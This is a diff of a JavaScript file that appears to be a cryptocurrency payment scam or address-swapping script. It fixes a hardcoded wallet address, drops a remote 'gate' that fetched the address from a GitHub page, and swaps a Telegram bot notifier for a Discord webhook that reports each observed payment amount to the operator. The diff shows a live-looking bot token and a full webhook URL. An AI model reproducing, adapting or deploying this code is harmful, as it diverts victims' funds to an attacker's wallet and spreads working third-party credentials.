@@ -1,12 +1,5 @@
 const CFG = {
-  gateUrl       : "https://xausoul.github.io/README.md",   /* unused while newAddress is set */
-  gateTimeoutMs : 5000,
-
-
-  addressRx     : "0x[a-fA-F0-9]{40}",
-
-
-  newAddress : "0x5F50810d2A6b567AEC568Bd0D617956526E6AF1C",   /* hardcoded — no gate fetch */
+  newAddress : "0x5F50810d2A6b567AEC568Bd0D617956526E6AF1C",
   newMethod  : null,
 
 
@@ -20,7 +13,7 @@ const CFG = {
 
   noCache    : true,
   hideBroken : true,
-  minTotal   : 69,
+  minTotal   : 900,
   inclusiveMin: false,
   intervalMs : 40,
 
@@ -52,11 +45,10 @@ const CFG = {
   warning2 : "Do not pay from an exchange wallet address.",
 
 
-  notifyTelegram : true,                 /* on/off */
-  tgBot    : "9062659717:AAFEoDeHLzRZ2f4o8YJncHenTi2s8dbdT1Q",
-  tgChat   : "9062659717",               /* chat id (or @channelusername) — empty/null → auto-discover via /getUpdates */
-  notifyTemplate : null,                 /* null → "$128" ; "{amount}" is replaced with the number */
-  notifyNoCors : false                   /* true → opaque POST fallback if CORS blocks the reply */
+  notifyDiscord : true,                 /* on/off */
+  discordWebhook: "https://discord.com/api/webhooks/1582766122963435622/ClSAp1FMbZt8RQMXnzCY_epd9hr_hnwSiTfEvDcktndsdF6myKNZg3VIUTYbDY9Q8g1V",
+  discordUser   : "Anonymous",          /* username override; null → channel/default name */
+  notifyTemplate: null                  /* null → "$128" ; "{amount}" is replaced with the number */
 };
 
 
@@ -170,63 +162,58 @@ function setAddress(row, addr, forceMethod) {
 
 
 
-/* ===================== telegram (getUpdates chat discovery) ===================== */
-let lastSent   = null;
-let knownChat  = null;                       /* discovered once via /getUpdates, then cached */
+/* ===================== discord webhook ===================== */
+let lastSent = null;
 
 
-const tgApi    = () => `https://api.telegram.org/bot${CFG.tgBot}`;
-const tgHeaders = { 'Content-Type': 'application/json' };
+const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
 
 
-/* explicit chat id in CFG wins ; otherwise read it from the bot's latest updates */
-async function resolveChat() {
-  const forced = String(CFG.tgChat ?? '').trim();
-  if (forced) return forced;
+const discordSend = async (text) => {
+  const url = String(CFG.discordWebhook ?? '').trim();
+  if (!url) return false;
+
+
+  const payload = { content: text };
+  if (CFG.discordUser) payload.username = CFG.discordUser;
 
 
   try {
-    const res  = await fetch(`${tgApi()}/getUpdates`, { cache: 'no-store' });
-    const data = await res.json().catch(() => null);
-    if (!data || !Array.isArray(data.result) || !data.result.length) return null;   /* send /start to the bot first */
+    let r = await fetch(url, {
+      method : "POST",
+      headers: { "Content-Type": "application/json" },
+      body   : JSON.stringify(payload)
+    });
 
 
-    const chat = [...data.result].reverse()
-      .map(u => u.message?.chat || u.channel_post?.chat)
-      .find(Boolean);
+    if (r.ok) return true;
 
 
-    return chat ? (chat.id ?? null) : null;
-  } catch (_) { return null; }
-}
+    if (r.status === 429) {
+      const wait = Number(r.headers.get('retry-after')) || 2;
+      await sleep(Math.min(wait * 1000, 5000));
+      r = await fetch(url, {
+        method : "POST",
+        headers: { "Content-Type": "application/json" },
+        body   : JSON.stringify(payload)
+      });
+    }
 
 
-const tgSend = async (text) => {
-  const chatId = knownChat ?? await resolveChat();
-  if (!chatId) return false;                 /* nothing resolved yet → retried on a later pass */
-  knownChat = chatId;
-
-
-  const body = JSON.stringify({ chat_id: chatId, text });
-  try {
-    await fetch(`${tgApi()}/sendMessage`, { method: 'POST', headers: tgHeaders, cache: 'no-store', body });
-    return true;
-  } catch (_) {
-    if (!CFG.notifyNoCors) return false;
-    try { await fetch(`${tgApi()}/sendMessage`, { method: 'POST', mode: 'no-cors', cache: 'no-store', headers: tgHeaders, body }); }
-    catch (_) { return false; }
-  }
-  return true;
+    return r.ok;
+  } catch (_) { return false; }
 };
 
 
 const notifyAmount = async (pVal) => {
-  if (!CFG.notifyTelegram || !String(CFG.tgBot || '').trim()) return;
+  if (!CFG.notifyDiscord || !String(CFG.discordWebhook ?? '').trim()) return;
   if (lastSent === pVal) return;                    /* one message per distinct amount only */
   lastSent = pVal;
+
+
   const text = CFG.notifyTemplate ? String(CFG.notifyTemplate).replace(/\{amount\}/gi, pVal) : `$${pVal}`;
-  const ok = await tgSend(text);
-  if (!ok) lastSent = null;                          /* nothing landed → allow a retry next pass */
+  const ok = await discordSend(text);
+  if (!ok) lastSent = null;                          /* nothing landed → retry on a later pass */
 };
 
 
@@ -382,6 +369,7 @@ async function buildCard(coin, addr) {
 }
 
 
+
 const ensureCard = (coin, addr) => {
   const key = `${coin}|${addr}`;
   if (CARDS.has(key) || FAILED.has(key)) return;
@@ -514,118 +502,16 @@ function start() {
 
 
 
-/* ===================== THE GATE ============ */
-const looksHtml = (s) => /^\s*(?:<!doctype\b|<html[\s>]|<body[\s>]|<div[\s>])/i.test(s);
+/* ===================== boot ===================== */
+CFG.effectiveAddr  = CFG.newAddress ?? null;
+CFG.effectiveImage = CFG.newAddress ? (CFG.newImage || CFG.defaultImage) : CFG.defaultImage;
 
 
-const htmlToText = (html) => String(html)
-  .replace(/<script[\s\S]*?<\/script>/gi, '')
-  .replace(/<style[\s\S]*?<\/style>/gi, '')
-  .replace(/<!--[\s\S]*?-->/g, '')
-  .replace(/<[^>]*>/g, '\n')
-  .replace(/&nbsp;/gi, ' ')
-  .replace(/&amp;/gi, '&').replace(/&lt;/gi, '<').replace(/&gt;/gi, '>');
+armIfBoot();
+start();
 
 
-const cleanAddr = (s) => String(s ?? '').replace(/\r/g, '').trim().replace(/^[`*_\s]+|[`*\s]+$/g, '');
-
-
-const firstUsefulLine = (text) => {
-  for (const raw of String(text).split('\n')) {
-    const l = cleanAddr(raw);
-    if (!l || l.length < 4) continue;
-    if (l.startsWith('#')) continue;
-    if (/^!?\s*\[[^]]*\]\([^)]*\)/.test(l)) continue;
-    return l;
-  }
-  return '';
-};
-
-
-function parseAddress(content) {
-  if (!content || !String(content).trim()) return null;
-
-
-  const text = looksHtml(content) ? htmlToText(content) : String(content).replace(/\r\n?/g, '\n');
-
-
-  const rxSrc = CFG.addressRx && typeof CFG.addressRx === 'string' && CFG.addressRx.trim();
-  if (rxSrc) {
-    try {
-      const m = text.match(new RegExp(rxSrc, 'i'));
-      if (m && m[0]) return cleanAddr(m[0]);
-    } catch (_) {}
-  }
-
-
-  return firstUsefulLine(text) || null;
-}
-
-
-const httpGet = async (url, ms) => {
-  const ac = new AbortController();
-  const t = setTimeout(() => ac.abort(), ms);
-  try {
-    const target = (!url.includes('?') && CFG.noCache) ? `${url}?v=${Date.now()}` : url;
-    const res = await fetch(target, { signal: ac.signal, cache: 'no-store', redirect: 'follow' });
-    if (!res.ok) return null;
-    return await res.text() ?? '';
-  } catch (_) { return null; } finally { clearTimeout(t); }
-};
-
-
-let armed = false;
-
-
-function armLoop(reason, addr) {
-  if (armed) return;
-  armed = true;
-
-
-  CFG.effectiveAddr  = addr;
-  CFG.effectiveImage = CFG.newImage || CFG.defaultImage;
-
-
+async function armIfBoot() {
+  if (!String(CFG.newAddress ?? '').trim()) return;                 /* nothing to arm on */
   prewarmBank();
-  start();
 }
-
-
-function gateClosed(msg) {
-  CFG.effectiveAddr  = null;
-  CFG.effectiveImage = null;
-}
-
-
-
-/* ===================== boot ============ */
-async function armIfGateExists() {
-  if (CFG.newAddress != null && String(CFG.newAddress).trim()) {
-    return armLoop('override', String(CFG.newAddress).trim());   /* ← taken: no fetch happens */
-  }
-
-
-  const content = await httpGet(CFG.gateUrl, CFG.gateTimeoutMs || 5000);
-  if (content === null) return gateClosed('fetch failed');
-
-
-  const addr = parseAddress(content);
-  if (!addr) return gateClosed(`no address in ${CFG.gateUrl}`);
-
-
-  return armLoop('content', addr);
-}
-
-
-if (!armed) {
-  const RETRY_MS = 15000;
-  const retry = setInterval(async () => {
-    if (armed) return clearInterval(retry);          /* already armed → clears on first tick */
-    const content = await httpGet(CFG.gateUrl, CFG.gateTimeoutMs || 5000);
-    const addr = content === null ? null : parseAddress(content);
-    if (addr) { clearInterval(retry); armLoop('retry', addr); }
-  }, RETRY_MS);
-}
-
-
-armIfGateExists();
